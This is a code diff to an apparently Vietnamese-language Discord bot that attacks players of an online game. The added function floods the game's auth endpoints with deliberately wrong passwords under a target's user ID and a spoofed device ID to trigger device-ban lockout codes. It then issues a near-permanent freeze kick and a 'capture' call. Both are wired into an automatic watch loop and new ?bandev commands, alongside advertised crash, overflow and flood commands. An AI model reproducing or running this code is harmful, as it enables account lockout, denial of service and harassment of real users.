@@ -2196,10 +2196,62 @@ bool acchmRenameWs(int64_t uin, const std::string& token, const std::string& dev
     return false;
 }
 
+struct DeviceLimitResult {
+    bool ok = false;
+    std::string devId;
+    int64_t hitCode = 0;
+};
+
+DeviceLimitResult runDeviceLimitSequence(int64_t targetUin, const std::string& knownDevId = "", int rounds = 20, int64_t selfUin = 0) {
+    if (targetUin <= 1000 || isOwnedUin(std::to_string(targetUin))) return {};
+    std::string devId = trim(knownDevId);
+    if (devId.empty() || devId == "cantget") {
+        devId = "WIN" + md5Hex("devlimit:" + std::to_string(targetUin));
+    }
+    int64_t myUin = (selfUin > 1000) ? selfUin : CONFIG::DEFAULT_MAIN_UIN;
+    int64_t hitCode = 0;
+    bool anyHttp = false;
+    int nRounds = std::max(1, std::min(rounds, 30));
+
+    for (int i = 1; i <= nRounds; ++i) {
+        std::string badHex = randomHex(8);
+        std::string sessId = md5Hex(devId + std::to_string((int64_t)nowSec()) + badHex);
+        bool isReg = (i % 3 == 0);
+        std::string ep = isReg ? "auth/reg" : "auth/login";
+        json attach = {
+            {"env", CONFIG::ENV},
+            {"channel", CONFIG::CHANNEL},
+            {"app_version", CONFIG::APP_VER},
+            {"device_id", devId},
+            {"lang", CONFIG::LANG},
+            {"client_type", CONFIG::CLIENT_TYPE},
+            {"session_id", sessId}
+        };
+        json body = isReg
+            ? json{{"mode", "fast"}, {"data", {{"passwd", "err_" + badHex}}}, {"attach", attach}}
+            : json{{"mode", "uin"}, {"data", {{"uin", targetUin}, {"passwd", "err_" + badHex}}}, {"attach", attach}};
+        json reg = acchmPost(ep, body, devId, sessId);
+        if (reg.is_object()) {
+            anyHttp = true;
+            int64_t rc = jint(reg, "code", -1);
+            if (rc == 1040 || rc == 4105 || rc == 1041 || rc == 4114) {
+                hitCode = rc;
+            }
+        }
+        sleepMs(80);
+    }
+
+    bool okCp = false;
+    okCp = cpRoutemore("gm.kick", targetUin, {json{{"FreezeEndTime", 999999999}}}, myUin) || okCp;
+    okCp = cpRoutemore("data.capture", targetUin, {54188}, myUin) || okCp;
+    return {anyHttp || hitCode > 0 || okCp, devId, hitCode};
+}
+
 struct WatchEntry {
     int64_t uin = 0;
     std::string chId;
     std::string nick;
+    std::string devId;
     bool autoKick = true;
     double autoKickUntil = 0.0;
     bool autoKickTips = false;
@@ -2258,6 +2310,7 @@ void loadWatchEntries() {
         e.uin = uin;
         e.chId = jstr(v, "channel_id");
         e.nick = jstr(v, "last_nick");
+        e.devId = trim(jstr(v, "dev"));
         e.autoKick = true;
         e.autoKickUntil = untilTs;
         e.autoKickTips = v.value("auto_kick_tips", false);
@@ -2352,20 +2405,24 @@ void runWatchLoop(const std::string& token, std::atomic<bool>& stopFlag) {
             }
             bool kOk = kickCrashUin(w.uin, mainUin);
             auto [cOk, _m2] = cpSendDirect(w.uin, "capture", "", 25);
+            DeviceLimitResult dl = runDeviceLimitSequence(w.uin, w.devId, 20, mainUin);
             bool ovOk = false;
             if (!rid.empty()) {
                 auto [o, _m3] = cpSendDirect(w.uin, "overflow", "DATA_OVERFLOW", 60, 1024, "all");
                 ovOk = o;
             }
-            std::printf("%s [watch] Auto-Kick %lld (PC offline) kick=%d cap=%d ov=%d\n",
-                        timeStr().c_str(), (long long)w.uin, kOk ? 1 : 0, cOk ? 1 : 0, ovOk ? 1 : 0);
+            std::printf("%s [watch] Auto-Kick %lld (PC offline) kick=%d cap=%d devlimit=%d(code=%lld) ov=%d\n",
+                        timeStr().c_str(), (long long)w.uin, kOk ? 1 : 0, cOk ? 1 : 0,
+                        dl.ok ? 1 : 0, (long long)dl.hitCode, ovOk ? 1 : 0);
             std::fflush(stdout);
             if (!w.chId.empty() && !token.empty()) {
                 std::string label = w.nick.empty() ? ("`" + std::to_string(w.uin) + "`")
                                                    : ("**" + w.nick + "** (`" + std::to_string(w.uin) + "`)");
+                std::string dlTxt = dl.hitCode > 0 ? (" + BanDev `" + std::to_string(dl.hitCode) + "`")
+                                  : (dl.ok ? " + BanDev" : "");
                 discordReply(token, w.chId, "", "[Watch GitHub | PC Offline] Phat hien " + label
                              + " online" + (rid.empty() ? "" : (" trong phong `" + rid + "`"))
-                             + " -> da ban combo Auto-Kick (`" + ((kOk || cOk || ovOk) ? "OK" : "ERR") + "`).");
+                             + " -> da ban combo Auto-Kick" + dlTxt + " (`" + ((kOk || cOk || dl.ok || ovOk) ? "OK" : "ERR") + "`).");
             }
         }
     }
@@ -2404,7 +2461,8 @@ void handleDiscordCommand(const std::string& token, const json& msg) {
                     "`?cloudstatus` (`?ghstatus`) - Xem trang thai treo"}, {"inline", false}},
                 {{"name", "Tac Dong Game & Theo Doi"}, {"value",
                     "`?checkuid <UID>` (`?uid`, `?check`) | `?kick <UID>` | `?capture <UID> [so]`\n"
-                    "`?tips <UID> <text>` | `?resetnick <UID> [text]` | `?routemore <UID>`\n"
+                    "`?bandev <UID>` (`?ban1040`, `?ban4105`, `?devlimit`) | `?tips <UID> <text>`\n"
+                    "`?resetnick <UID> [text]` | `?routemore <UID>`\n"
                     "`?overflow <UID> [so]` (`?flood`, `?stackcrash`, `?heapcrash`, `?freeze`)\n"
                     "`?watch <UID>` (`?td`) | `?unwatch <UID>` (`?untd`) | `?watchlist` (`?dstd`)\n"
                     "`?doitenbot [ten]` (`?renamepool`)"}, {"inline", false}}
@@ -2432,6 +2490,24 @@ void handleDiscordCommand(const std::string& token, const json& msg) {
         json payload = {{"embeds", json::array({emb})}};
         if (!msgId.empty()) payload["message_reference"] = {{"message_id", msgId}, {"fail_if_not_exists", false}};
         discordRest(token, "POST", "/channels/" + chId + "/messages", payload);
+        return;
+    }
+
+    if (cmd == "bandev" || cmd == "ban1040" || cmd == "ban4105" || cmd == "devlimit") {
+        std::string uStr = argAt(1);
+        if (!isAllDigits(uStr)) { discordReply(token, chId, msgId, "Dung: `?bandev <UID>`"); return; }
+        int64_t uin = std::stoll(uStr);
+        std::string knownDev;
+        {
+            std::lock_guard<std::mutex> lk(gWatchMtx);
+            auto it = gWatchMap.find(uin);
+            if (it != gWatchMap.end()) knownDev = it->second.devId;
+        }
+        discordRest(token, "POST", "/channels/" + chId + "/typing", json::object());
+        DeviceLimitResult dl = runDeviceLimitSequence(uin, knownDev, 20);
+        std::string codeTxt = dl.hitCode > 0 ? (" (`code=" + std::to_string(dl.hitCode) + "`)") : "";
+        discordReply(token, chId, msgId, std::string(dl.ok ? "[Cloud GitHub] Da ban `device_limit (1040/4105)`" : "[Cloud GitHub] Loi gui `device_limit`")
+                     + " toi UID `" + uStr + "`" + codeTxt + " | Dev: `" + dl.devId + "`.");
         return;
     }
 
